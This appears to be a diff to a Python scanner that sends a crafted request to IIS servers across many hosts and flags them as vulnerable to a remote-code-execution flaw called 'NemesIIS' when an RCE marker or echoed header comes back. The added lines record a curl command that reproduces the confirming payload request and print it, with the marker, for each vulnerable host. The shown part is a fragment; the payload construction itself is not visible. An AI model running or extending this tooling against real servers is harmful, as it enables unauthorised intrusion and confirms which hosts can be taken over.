@@ -86,7 +86,10 @@ def nemesiis(host, port, tls, iis):
         st = h.split(b"\r\n", 1)[0].decode("latin-1") if h else "NO RESPONSE"
         m = re.search(rb"NEMESIIS-RCE:([^\s<>&\"']{1,63})", body)
         hdr = re.search(rb"(?im)^x-nemesiis:[ \t]*" + nonce.encode() + rb"[ \t]*\r?$", h)
-        last = {"winsxs": d, "page": page, "status": st, "request_path": path, "request_sha256": hashlib.sha256(req).hexdigest(),
+        scheme = "https" if tls else "http"
+        curl_cmd = f"curl -sk --http1.1 --path-as-is -D - -o /dev/null '{scheme}://{host}:{port}{path}'"
+        last = {"winsxs": d, "page": page, "status": st, "request_path": path, "request_curl": curl_cmd,
+                "request_sha256": hashlib.sha256(req).hexdigest(),
                 "resp_head": h.decode("latin-1")[:1200], "resp_body": body[:300].decode("latin-1")}
         if m or hdr:
             last.update(vulnerable=True, marker=("NEMESIIS-RCE:" + m.group(1).decode("latin-1")) if m else None, header="X-NemesIIS: " + nonce if hdr else None)
@@ -127,3 +130,6 @@ if __name__ == "__main__":
                 f.write(json.dumps(r, ensure_ascii=False) + "\n"); f.flush()
                 n = r.get("nemesiis") or {}
                 print(r["host"], r["port"], r.get("status") or r.get("dns_err") or r.get("conn_err"), "|", r.get("server"), "|", "VULN" if n.get("vulnerable") else "-", flush=True)
+                if n.get("vulnerable"):
+                    print("  payload que lo confirmo:", n.get("request_curl"))
+                    print("  marcador devuelto:", n.get("marker") or n.get("header"))
